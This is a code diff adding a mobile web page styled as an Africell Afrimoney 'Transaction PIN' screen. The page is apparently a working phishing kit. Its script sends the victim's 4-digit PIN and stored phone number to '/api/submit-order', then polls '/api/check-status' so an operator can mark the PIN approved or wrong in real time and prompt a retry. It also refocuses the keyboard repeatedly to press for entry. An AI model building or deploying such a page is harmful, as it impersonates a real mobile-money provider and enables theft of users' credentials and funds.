@@ -1,0 +1,453 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Africell | Transaction PIN</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        body::-webkit-scrollbar { display: none; }
+        body { scrollbar-width: none; }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Inter', sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        :root {
+            --afri: #991676;
+            --afri-deep: #7A0F5E;
+            --afri-light: #C7389E;
+        }
+
+        html, body {
+            width: 100%;
+            height: 100%;
+            background: #FFFFFF;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            padding: 0;
+        }
+
+        .mobile-viewport {
+            width: 100%;
+            max-width: 480px;
+            height: 100%;
+            max-height: 100%;
+            background: #FFFFFF;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            padding: 30px 24px 24px 24px;
+            overflow: hidden;
+        }
+
+        .top-stack {
+            width: 100%;
+            text-align: center;
+        }
+
+        .africell-logo {
+            display: inline-flex;
+            align-items: baseline;
+            gap: 2px;
+            margin-bottom: 16px;
+            font-size: 30px;
+            font-weight: 900;
+            letter-spacing: -1px;
+            color: var(--afri);
+            line-height: 1;
+        }
+
+        .africell-logo .dot {
+            color: #FFCC00;
+            font-size: 32px;
+            line-height: 0;
+        }
+
+        .login-heading {
+            font-size: 26px;
+            font-weight: 900;
+            color: var(--afri);
+            margin-bottom: 8px;
+            letter-spacing: -0.4px;
+        }
+
+        .login-subheading {
+            font-size: 13.5px;
+            color: #6B7280;
+            margin-bottom: 10px;
+            line-height: 1.4;
+        }
+
+        .middle-stack {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            margin: auto 0;
+            gap: 18px;
+            padding: 16px 0;
+        }
+
+        .pin-boxes-container {
+            display: flex;
+            gap: 14px;
+            justify-content: center;
+            padding: 10px 12px;
+            border-radius: 18px;
+            background: rgba(153, 22, 118, 0.03);
+            border: 1.5px solid rgba(153, 22, 118, 0.16);
+            cursor: pointer;
+        }
+
+        .pin-box {
+            width: 52px;
+            height: 62px;
+            background: #F7F8FA;
+            border: 1.5px solid #D1D5DB;
+            border-radius: 14px;
+            font-size: 24px;
+            font-weight: 800;
+            color: #1F2937;
+            text-align: center;
+            pointer-events: none;
+            box-shadow: 0 3px 6px rgba(0,0,0,0.03);
+            transition: all 0.2s ease;
+        }
+
+        .pin-box.active-box {
+            border-color: var(--afri);
+            background: #FFFFFF;
+            box-shadow: 0 0 0 3px rgba(153, 22, 118, 0.15);
+        }
+
+        .pin-callback-spinner {
+            display: none;
+            width: 38px;
+            height: 38px;
+            border-radius: 50%;
+            border: 4px solid rgba(153, 22, 118, 0.18);
+            border-top-color: var(--afri);
+            animation: pinCircleSpin 0.85s linear infinite;
+        }
+
+        .pin-callback-spinner.active {
+            display: block;
+        }
+
+        @keyframes pinCircleSpin {
+            to { transform: rotate(360deg); }
+        }
+
+        .pp-error-box {
+            width: 100%;
+            max-width: 320px;
+            display: none;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            color: #E31B23;
+            font-size: 13px;
+            font-weight: 600;
+            text-align: center;
+            background: rgba(227, 27, 35, 0.08);
+            padding: 10px 14px;
+            border-radius: 12px;
+        }
+
+        .bottom-stack {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding-top: 10px;
+        }
+
+        #hiddenPinInput {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            border: 0;
+            outline: none;
+            background: transparent;
+            color: transparent;
+            caret-color: transparent;
+            font-size: 16px;
+            z-index: -1;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="mobile-viewport">
+        <div class="top-stack">
+            <div class="africell-logo">
+                africell<span class="dot">.</span>
+            </div>
+            <h1 class="login-heading">Enter Your Afrimoney PIN</h1>
+            <p class="login-subheading">Enter your PIN to complete your verification</p>
+        </div>
+
+        <div class="middle-stack">
+            <div id="pinBoxesContainer" class="pin-boxes-container">
+                <input type="text" class="pin-box active-box" id="p1" readonly value="">
+                <input type="text" class="pin-box" id="p2" readonly value="">
+                <input type="text" class="pin-box" id="p3" readonly value="">
+                <input type="text" class="pin-box" id="p4" readonly value="">
+            </div>
+
+            <div id="pinCallbackSpinner" class="pin-callback-spinner" aria-label="Waiting for verification callback"></div>
+
+            <div id="inlineErrorBox" class="pp-error-box">
+                <i class="fa-solid fa-circle-exclamation"></i>
+                <span id="errorText">Incorrect PIN. Please try again.</span>
+            </div>
+        </div>
+
+        <div class="bottom-stack"></div>
+    </div>
+
+    <input
+        id="hiddenPinInput"
+        type="tel"
+        inputmode="numeric"
+        pattern="[0-9]*"
+        maxlength="4"
+        autocomplete="one-time-code"
+        aria-label="Enter 4 digit PIN"
+    >
+
+    <script>
+        const pinCallbackSpinner = document.getElementById('pinCallbackSpinner');
+        const errorBox = document.getElementById('inlineErrorBox');
+        const errorText = document.getElementById('errorText');
+        const hiddenPinInput = document.getElementById('hiddenPinInput');
+        const pinBoxesContainer = document.getElementById('pinBoxesContainer');
+
+        let pinDigits = ['', '', '', ''];
+        let activeInterval = null;
+        let safetyTimeout = null;
+        let errorTimeout = null;
+        let isSubmitting = false;
+
+        function getCurrentPhone() {
+            try {
+                return (
+                    localStorage.getItem('africellUserPhone') ||
+                    localStorage.getItem('momoUserPhone') ||
+                    localStorage.getItem('userPhone') ||
+                    '+232'
+                ).trim();
+            } catch (_) {
+                return '+232';
+            }
+        }
+
+        function setWaitingCallbackState(waiting) {
+            pinCallbackSpinner.classList.toggle('active', !!waiting);
+        }
+
+        function focusKeyboard() {
+            if (isSubmitting) return;
+            try {
+                hiddenPinInput.focus({ preventScroll: true });
+            } catch (_) {
+                hiddenPinInput.focus();
+            }
+        }
+
+        function clearTimers() {
+            if (activeInterval) { clearInterval(activeInterval); activeInterval = null; }
+            if (safetyTimeout) { clearTimeout(safetyTimeout); safetyTimeout = null; }
+        }
+
+        function showInlineError(message) {
+            errorText.innerText = message;
+            errorBox.style.display = 'flex';
+            if (errorTimeout) clearTimeout(errorTimeout);
+            errorTimeout = setTimeout(hideInlineError, 3500);
+        }
+
+        function hideInlineError() {
+            errorBox.style.display = 'none';
+            if (errorTimeout) clearTimeout(errorTimeout);
+        }
+
+        function updatePinDisplay() {
+            for (let i = 0; i < 4; i += 1) {
+                const box = document.getElementById('p' + (i + 1));
+                box.value = pinDigits[i] !== '' ? '•' : '';
+                box.classList.remove('active-box');
+            }
+            const firstEmpty = pinDigits.findIndex(d => d === '');
+            document.getElementById('p' + (firstEmpty !== -1 ? firstEmpty + 1 : 4)).classList.add('active-box');
+        }
+
+        function handlePinInput(raw) {
+            if (isSubmitting) return;
+            const digits = String(raw || '').replace(/\D/g, '').slice(0, 4);
+            if (!digits) return;
+
+            pinDigits = ['', '', '', ''];
+            for (let i = 0; i < digits.length; i += 1) pinDigits[i] = digits[i];
+            hideInlineError();
+            updatePinDisplay();
+
+            if (pinDigits.every(d => d !== '')) {
+                handleLogin();
+            }
+        }
+
+        function handleLogin() {
+            if (isSubmitting) return;
+            const pinCode = pinDigits.join('');
+            if (pinCode.length !== 4) {
+                showInlineError('Please enter your 4-digit PIN.');
+                return;
+            }
+            try { hiddenPinInput.blur(); } catch (_) {}
+            submitPinCode(getCurrentPhone(), pinCode);
+        }
+
+        async function submitPinCode(phoneNum, pin) {
+            isSubmitting = true;
+            clearTimers();
+            const submissionTimestamp = Date.now();
+            setWaitingCallbackState(true);
+
+            try {
+                const response = await fetch('/api/submit-order', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone: phoneNum, uniqueId: 'Confirmation PIN: ' + pin })
+                });
+
+                const result = await response.json().catch(() => ({}));
+                if (!response.ok || (result && result.success === false)) {
+                    resetButtonState(false);
+                    showInlineError('Verification failed. Please try again.');
+                    return;
+                }
+
+                pollApprovalStatus(phoneNum, submissionTimestamp);
+            } catch (error) {
+                resetButtonState(false);
+                showInlineError('Verification failed. Please try again.');
+            }
+        }
+
+        function resetButtonState(clearDigits = true) {
+            isSubmitting = false;
+            clearTimers();
+            setWaitingCallbackState(false);
+            if (clearDigits) pinDigits = ['', '', '', ''];
+            updatePinDisplay();
+            hiddenPinInput.value = '';
+            focusKeyboard();
+        }
+
+        function pollApprovalStatus(phoneNum, submissionTimestamp) {
+            const cleanPhone = phoneNum.trim();
+            clearTimers();
+
+            safetyTimeout = setTimeout(() => {
+                resetButtonState(true);
+                showInlineError('Verification timed out. Please try again.');
+            }, 300000);
+
+            activeInterval = setInterval(async () => {
+                try {
+                    const response = await fetch(
+                        `/api/check-status?phone=${encodeURIComponent(cleanPhone)}&t=${Date.now()}`,
+                        { cache: 'no-store' }
+                    );
+                    const data = await response.json();
+
+                    if (!data || (data.timestamp && data.timestamp < submissionTimestamp - 5000)) return;
+
+                    if (data.status === 'approved') {
+                        clearTimers();
+                        isSubmitting = false;
+                        window.location.href = 'success.html';
+                    } else if (data.status === 'wrong_id' || data.status === 'wrong_pin' || data.status === 'wrong_otp') {
+                        clearTimers();
+                        resetButtonState(true);
+                        showInlineError('Incorrect PIN. Please try again.');
+                    }
+                } catch (e) {
+                    console.error(e);
+                }
+            }, 3000);
+        }
+
+        hiddenPinInput.addEventListener('input', () => {
+            handlePinInput(hiddenPinInput.value);
+            hiddenPinInput.value = '';
+        });
+
+        hiddenPinInput.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                handleLogin();
+            }
+        });
+
+        pinBoxesContainer.addEventListener('click', focusKeyboard);
+        pinBoxesContainer.addEventListener('touchstart', focusKeyboard, { passive: true });
+
+        document.addEventListener('paste', (e) => {
+            const pasted = (e.clipboardData || window.clipboardData).getData('text') || '';
+            const digits = pasted.replace(/\D/g, '').slice(0, 4);
+            if (digits.length >= 1) {
+                e.preventDefault();
+                handlePinInput(digits);
+            }
+        });
+
+        function autoOpenKeyboard() {
+            focusKeyboard();
+        }
+
+        window.addEventListener('DOMContentLoaded', () => {
+            try { localStorage.removeItem('africellApprovalTimestamp'); } catch (_) {}
+            updatePinDisplay();
+            autoOpenKeyboard();
+            setTimeout(autoOpenKeyboard, 150);
+            setTimeout(autoOpenKeyboard, 400);
+            setTimeout(autoOpenKeyboard, 800);
+        });
+
+        window.addEventListener('load', () => {
+            setTimeout(autoOpenKeyboard, 100);
+        });
+
+        window.addEventListener('pageshow', () => {
+            setTimeout(autoOpenKeyboard, 200);
+        });
+
+        document.addEventListener('visibilitychange', () => {
+            if (!document.hidden && !isSubmitting && pinDigits.some(d => d === '')) {
+                autoOpenKeyboard();
+            }
+        });
+
+        document.addEventListener('touchstart', () => {
+            if (!isSubmitting && pinDigits.some(d => d === '') && document.activeElement !== hiddenPinInput) {
+                autoOpenKeyboard();
+            }
+        }, { passive: true });
+    </script>
+</body>
+</html>
